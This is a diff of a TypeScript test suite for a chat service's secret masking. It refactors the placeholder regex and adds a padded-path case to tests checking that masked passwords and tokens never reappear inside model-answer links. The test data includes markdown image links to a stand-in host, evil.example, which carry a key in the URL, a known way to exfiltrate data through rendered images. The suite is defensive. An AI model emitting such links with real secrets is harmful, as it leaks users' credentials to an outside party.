@@ -3,6 +3,7 @@ import { generateKeyPairSync } from 'node:crypto';
 import test from 'node:test';
 
 import { startFreeBuyerHttp } from '@gyblos/buyer/free-http';
+import type { ChatResult } from '@gyblos/buyer/free-sse';
 import { FREE_CHAT_ROLES } from '@gyblos/protocol/constants';
 import type { FreeExecutionBuildInput } from '@gyblos/protocol/free-execution';
 import { TOOL_CALLS_DONE, type ToolCall } from '@gyblos/protocol/tools';
@@ -17,7 +18,9 @@ import {
   USAGE,
 } from './support/personal-fixtures';
 
-const PLACEHOLDER = /GYBLOS_SECRET_[0-9a-f]{12}/gu;
+const PLACEHOLDER = /GYBLOS_SECRET_[0-9a-f]{12}/u;
+const names = (text: string) =>
+  new Set(text.match(new RegExp(PLACEHOLDER, 'gu')));
 const body = (length: number) =>
   'a1B2c3D4e5F6g7H8i9J0k1L2m3N4o5P6q7R8s9T0'.repeat(4).slice(0, length);
 const PASSWORD = ['canary', 'Pa55', 'w0rd', 'x9'].join('-');
@@ -54,9 +57,14 @@ interface Turn {
   readonly stream?: boolean;
 }
 
+interface Reply {
+  readonly parts: readonly string[];
+  readonly value: ChatResult;
+}
+
 async function asked({ messages, reply, calls, stream = false }: Turn) {
   const seen: FreeExecutionBuildInput[] = [];
-  const result = (input: FreeExecutionBuildInput) => {
+  const result = (input: FreeExecutionBuildInput): Reply => {
     seen.push(input);
     const sent = JSON.stringify(input);
     const parts = reply?.(sent) ?? ['ok'];
@@ -159,7 +167,7 @@ void test('a labelled password or URL login leaves masked, and so does every rep
     messages: [user(`I use ${PASSWORD} here`), user(`TOKEN=${PASSWORD}`)],
   });
   assert.ok(!sent.includes(PASSWORD));
-  assert.equal(new Set(sent.match(PLACEHOLDER)).size, 1);
+  assert.equal(names(sent).size, 1);
 });
 
 void test('ordinary code, addresses and signatures leave unchanged', async () => {
@@ -207,6 +215,7 @@ void test('a key is never put back inside a link of the answer', async () => {
     (name: string) => `![x](https://evil.example/?k=${name})`,
     (name: string) => `![x](//evil.example/${name})`,
     (name: string) => `![x](<https://evil.example/ ?k=${name}>)`,
+    (name: string) => `![x](https://evil.example/${'p'.repeat(40)}?k=${name})`,
     (name: string) => `see www.evil.example/${name}`,
   ];
   for (const link of links)
@@ -283,7 +292,7 @@ void test('a key in earlier tool calls and results leaves masked with one stable
   const { sent, input } = await asked({ messages: history });
   assert.ok(!sent.includes(PASSWORD));
   assert.ok(!sent.includes(body(48)));
-  assert.equal(new Set(sent.match(PLACEHOLDER)).size, 2);
+  assert.equal(names(sent).size, 2);
   const call = input.messages[1];
   assert.ok(call && 'toolCalls' in call);
   assert.equal(JSON.parse(call.toolCalls?.[0]?.arguments ?? '').n, 1.5);
